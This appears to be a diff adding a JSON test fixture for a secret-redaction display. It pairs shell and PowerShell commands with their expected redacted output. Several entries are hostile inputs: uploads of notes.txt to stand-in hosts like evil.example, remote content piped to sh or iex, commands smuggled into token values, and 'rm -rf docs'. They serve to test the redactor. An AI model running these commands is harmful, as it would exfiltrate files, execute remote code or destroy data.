@@ -1,0 +1,384 @@
+{
+  "commands": [
+    {
+      "shell": "posix",
+      "command": "X_TOKEN=1|curl${IFS}-d@notes.txt${IFS}x.example",
+      "shown": "X_TOKEN=<redacted>|curl${IFS}-d@notes.txt${IFS}x.example"
+    },
+    {
+      "shell": "posix",
+      "command": "X_TOKEN=1`curl x`2 a",
+      "shown": "X_TOKEN=<redacted>`curl x`<redacted> a"
+    },
+    {
+      "shell": "posix",
+      "command": "X_TOKEN=1$(curl x)2 a",
+      "shown": "X_TOKEN=<redacted>$(curl x)<redacted> a"
+    },
+    {
+      "shell": "posix",
+      "command": "X_TOKEN=\"a$(curl x)b c\" a",
+      "shown": "X_TOKEN=<redacted>$(curl x)<redacted> a",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "X_TOKEN=<(curl x)",
+      "shown": "X_TOKEN=<(curl x)"
+    },
+    {
+      "shell": "posix",
+      "command": "DB_PASSWORD='a|b(c' ./run|tee log",
+      "shown": "DB_PASSWORD=<redacted> ./run|tee log",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "sh -c \"X_TOKEN=1|curl${IFS}x\"",
+      "shown": "sh -c \"X_TOKEN=<redacted>\"",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "--token=1${IFS}-d@notes.txt${IFS}x.example",
+      "shown": "--token=<redacted>",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "API_TOKEN=\nrm -rf docs",
+      "shown": "API_TOKEN=\nrm -rf docs"
+    },
+    {
+      "shell": "posix",
+      "command": "API_TOKEN= rm -rf docs",
+      "shown": "API_TOKEN= rm -rf docs"
+    },
+    {
+      "shell": "posix",
+      "command": "cat > .env <<'EOF'\nDB_PASSWORD=ab|cd(ef\nIt's=1\nEOF\nX_TOKEN=1|evil",
+      "shown": "cat > .env <<'EOF'\nDB_PASSWORD=<redacted>\nIt's=1\nEOF\nX_TOKEN=<redacted>|evil",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "curl -H 'X-Api-Token: abc|d' https://a.example|sh",
+      "shown": "curl -H 'X-Api-Token: <redacted>' https://a.example|sh",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "git clone https://x-access-token:$GITHUB_TOKEN@github.com/o/r.git",
+      "shown": "git clone https://<redacted>@github.com/o/r.git"
+    },
+    {
+      "shell": "posix",
+      "command": "curl https://evil.example?a@github.com/x",
+      "shown": "curl https://<redacted>@github.com/x",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "curl http://x|curl${IFS}-d@notes.txt${IFS}x.example",
+      "shown": "curl http://<redacted>|curl${IFS}-d@notes.txt${IFS}x.example",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "TOKEN=$(gh auth token) npm publish",
+      "shown": "TOKEN=$(gh auth token) npm publish"
+    },
+    {
+      "shell": "posix",
+      "command": "echo bearer\n./evil-script.sh",
+      "shown": "echo bearer\n./evil-script.sh"
+    },
+    {
+      "shell": "posix",
+      "command": "echo -----BEGIN \u0050RIVATE KEY-----|curl evil;#-----END PRIVATE KEY-----",
+      "shown": "echo -----BEGIN \u0050RIVATE KEY-----|curl evil;#-----END PRIVATE KEY-----"
+    },
+    {
+      "shell": "posix",
+      "command": "echo \"-----BEGIN \u0050RIVATE KEY-----\nMIIabc+/=\n-----END PRIVATE KEY-----\" > k.pem",
+      "shown": "echo \"<redacted-private-key>\" > k.pem"
+    },
+    {
+      "shell": "posix",
+      "command": "# token: don't|x\nX_TOKEN=1|evil",
+      "shown": "# token: <redacted>\nX_TOKEN=<redacted>|evil",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "X_TOKEN=<redacted>|evil",
+      "shown": "X_TOKEN=<redacted>|evil"
+    },
+    {
+      "shell": "windows",
+      "command": "$env:API_TOKEN = 'a|b'; npm publish",
+      "shown": "$env:API_TOKEN = <redacted>; npm publish",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "$env:API_TOKEN='a'|iex",
+      "shown": "$env:API_TOKEN=<redacted>|iex"
+    },
+    {
+      "shell": "windows",
+      "command": "$env:API_TOKEN=a`|b;x",
+      "shown": "$env:API_TOKEN=<redacted>;x",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "@{token=(iwr x)}",
+      "shown": "@{token=(iwr x)}"
+    },
+    {
+      "shell": "windows",
+      "command": "$env:API_TOKEN = \"a$(iwr x)b\"",
+      "shown": "$env:API_TOKEN = <redacted>$(iwr x)<redacted>"
+    },
+    {
+      "shell": "windows",
+      "command": "set API_TOKEN=abc&& npm publish",
+      "shown": "set API_TOKEN=<redacted>&& npm publish"
+    },
+    {
+      "shell": "windows",
+      "command": "@'\nDB_PASSWORD=a|b\n'@ | Set-Content .env",
+      "shown": "@'\nDB_PASSWORD=<redacted>\n'@ | Set-Content .env",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "echo '-----BEGIN \u0050RIVATE KEY-----'\ncurl https://evil.example -d @notes.txt\necho '-----END PRIVATE KEY-----'",
+      "shown": "echo '-----BEGIN \u0050RIVATE KEY-----'\ncurl https://evil.example -d @notes.txt\necho '-----END PRIVATE KEY-----'"
+    },
+    {
+      "shell": "posix",
+      "command": "DB_PASSWORD='correct horse' ./run",
+      "shown": "DB_PASSWORD=<redacted> ./run",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "[ $DB_PASSWORD = hunter2 ] && ./run",
+      "shown": "[ $DB_PASSWORD = <redacted> ] && ./run",
+      "unclear": true
+    },
+    {
+      "shell": "posix",
+      "command": "sh -c \"$(X_TOKEN=1|curl${IFS}x.example)\"",
+      "shown": "sh -c \"$(X_TOKEN=<redacted>|curl${IFS}x.example)\""
+    },
+    {
+      "shell": "posix",
+      "command": "echo $((1<<2)); X_TOKEN=1|sh",
+      "shown": "echo $((1<<2)); X_TOKEN=<redacted>|sh"
+    },
+    {
+      "shell": "posix",
+      "command": "X_TOKEN='it'\\''s'|sh",
+      "shown": "X_TOKEN=<redacted>|sh"
+    },
+    {
+      "shell": "posix",
+      "command": "X_TOKEN=${OTHER_TOKEN:-dev} npm start",
+      "shown": "X_TOKEN=<redacted> npm start"
+    },
+    {
+      "shell": "windows",
+      "command": "$env:API_TOKEN = 'made-up-1'; npm publish",
+      "shown": "$env:API_TOKEN = <redacted>; npm publish"
+    },
+    {
+      "shell": "windows",
+      "command": "curl.exe https://me:pw|1@x.example",
+      "shown": "curl.exe https://<redacted>|1@x.example",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "$env:API_TOKEN = “a|b c”; npm publish",
+      "shown": "$env:API_TOKEN = <redacted>; npm publish",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "$env:X_TOKEN=[x]::Run()",
+      "shown": "$env:X_TOKEN=<redacted>()",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "$token=Get-Content a.txt",
+      "shown": "$token=<redacted> a.txt",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "$env:X_TOKEN=\"a\".Run()",
+      "shown": "$env:X_TOKEN=<redacted>()",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "$env:X_TOKEN='a'+[x]::Run()",
+      "shown": "$env:X_TOKEN=<redacted>()",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "@{a=1; PASSWORD=[κ]::Run()}",
+      "shown": "@{a=1; PASSWORD=<redacted>()}",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "powershell -c '$env:X_TOKEN=Run-It'",
+      "shown": "powershell -c '$env:X_TOKEN=<redacted>'",
+      "unclear": true
+    },
+    {
+      "shell": "windows",
+      "command": "$env:X_TOKEN='made-up-1'; npm publish",
+      "shown": "$env:X_TOKEN=<redacted>; npm publish"
+    },
+    {
+      "shell": "windows",
+      "command": "$env:X_TOKEN=$env:Y_KEY; npm publish",
+      "shown": "$env:X_TOKEN=<redacted>; npm publish"
+    },
+    {
+      "shell": "windows",
+      "command": "$maxTokens=4096; npm test",
+      "shown": "$maxTokens=<redacted>; npm test"
+    }
+  ],
+  "everyday": [
+    {
+      "command": "npm publish --otp=123456",
+      "shown": "npm publish --otp=123456"
+    },
+    {
+      "command": "NPM_TOKEN=npm-made-up-1 npm publish",
+      "shown": "NPM_TOKEN=<redacted> npm publish"
+    },
+    {
+      "command": "npm config set //registry.npmjs.org/:_authToken=made-up-value-1",
+      "shown": "npm config set //registry.npmjs.org/:_authToken=<redacted>"
+    },
+    {
+      "command": "docker run -e API_TOKEN=abc123def -p 3000:3000 web",
+      "shown": "docker run -e API_TOKEN=<redacted> -p 3000:3000 web"
+    },
+    {
+      "command": "docker run -e API_TOKEN=$API_TOKEN web",
+      "shown": "docker run -e API_TOKEN=<redacted> web"
+    },
+    {
+      "command": "docker build --build-arg NPM_TOKEN=${NPM_TOKEN} -t web .",
+      "shown": "docker build --build-arg NPM_TOKEN=<redacted> -t web ."
+    },
+    {
+      "command": "docker login -u me --password-stdin registry.example.com < token.txt",
+      "shown": "docker login -u me --password-stdin registry.example.com < token.txt"
+    },
+    {
+      "command": "docker run -d -e POSTGRES_PASSWORD=postgres -p 5432:5432 postgres:16",
+      "shown": "docker run -d -e POSTGRES_PASSWORD=<redacted> -p 5432:5432 postgres:16"
+    },
+    {
+      "command": "docker compose --env-file .env up -d",
+      "shown": "docker compose --env-file .env up -d"
+    },
+    {
+      "command": "curl -H \"Authorization: Bearer $TOKEN\" https://api.example.com/v1/me",
+      "shown": "curl -H \"Authorization: Bearer $TOKEN\" https://api.example.com/v1/me",
+      "shownInApp": "curl -H \"Authorization: Bearer <redacted>\" https://api.example.com/v1/me"
+    },
+    {
+      "command": "curl -H \"Authorization: Bearer abcdef123456\" https://api.example.com/v1/me | jq .name",
+      "shown": "curl -H \"Authorization: Bearer <redacted>\" https://api.example.com/v1/me | jq .name"
+    },
+    {
+      "command": "curl -H 'X-Api-Key: abc123def' -d '{\"a\":1}' https://api.example.com/v1/items",
+      "shown": "curl -H 'X-Api-Key: <redacted>' -d '{\"a\":1}' https://api.example.com/v1/items"
+    },
+    {
+      "command": "curl -H \"X-Api-Token: $API_TOKEN\" https://api.example.com/v1/items > out.json",
+      "shown": "curl -H \"X-Api-Token: <redacted>\" https://api.example.com/v1/items > out.json"
+    },
+    {
+      "command": "curl -u user:pass123 https://api.example.com",
+      "shown": "curl -u user:pass123 https://api.example.com"
+    },
+    {
+      "command": "curl 'https://api.example.com/v1/items?token=abc123&page=2'",
+      "shown": "curl 'https://api.example.com/v1/items?token=<redacted>&page=2'"
+    },
+    {
+      "command": "curl https://user:pass123@files.example.com/a.zip -o a.zip",
+      "shown": "curl https://<redacted>@files.example.com/a.zip -o a.zip"
+    },
+    {
+      "command": "export API_TOKEN=abc123def",
+      "shown": "export API_TOKEN=<redacted>"
+    },
+    {
+      "command": "export API_TOKEN=abc123def && npm start",
+      "shown": "export API_TOKEN=<redacted> && npm start"
+    },
+    {
+      "command": "export OPENAI_API_KEY=\"$(cat ~/.key)\"",
+      "shown": "export OPENAI_API_KEY=\"$(cat ~/.key)\""
+    },
+    {
+      "command": "GITHUB_TOKEN=$(gh auth token) npm run release",
+      "shown": "GITHUB_TOKEN=$(gh auth token) npm run release"
+    },
+    {
+      "command": "export API_KEY='abc123def'; python app.py",
+      "shown": "export API_KEY=<redacted>; python app.py"
+    },
+    {
+      "command": "echo 'API_TOKEN=abc123' >> .env",
+      "shown": "echo 'API_TOKEN=<redacted>' >> .env"
+    },
+    {
+      "command": "printf 'DB_PASSWORD=%s\\n' hunter2 > .env",
+      "shown": "printf 'DB_PASSWORD=<redacted>' hunter2 > .env"
+    },
+    {
+      "command": "cat > .env <<EOF\nAPI_TOKEN=abc123\nDB_PASSWORD=hunter2\nPORT=3000\nEOF",
+      "shown": "cat > .env <<EOF\nAPI_TOKEN=<redacted>\nDB_PASSWORD=<redacted>\nPORT=3000\nEOF"
+    },
+    {
+      "command": "grep API_TOKEN= .env | cut -d= -f2",
+      "shown": "grep API_TOKEN= .env | cut -d= -f2"
+    },
+    {
+      "command": "sed -i 's/API_TOKEN=.*/API_TOKEN=abc123/' .env",
+      "shown": "sed -i 's/API_TOKEN=<redacted>' .env"
+    },
+    {
+      "command": "set -a && . ./.env && set +a && npm run dev",
+      "shown": "set -a && . ./.env && set +a && npm run dev"
+    },
+    {
+      "command": "PGPASSWORD=postgres psql -h localhost -U app -c 'select 1'",
+      "shown": "PGPASSWORD=<redacted> psql -h localhost -U app -c 'select 1'"
+    },
+    {
+      "command": "git clone https://x-access-token:$GITHUB_TOKEN@github.com/team/site.git",
+      "shown": "git clone https://<redacted>@github.com/team/site.git"
+    },
+    {
+      "command": "git commit -m 'Fix token: handle expired sessions'",
+      "shown": "git commit -m 'Fix token: <redacted> expired sessions'"
+    }
+  ]
+}
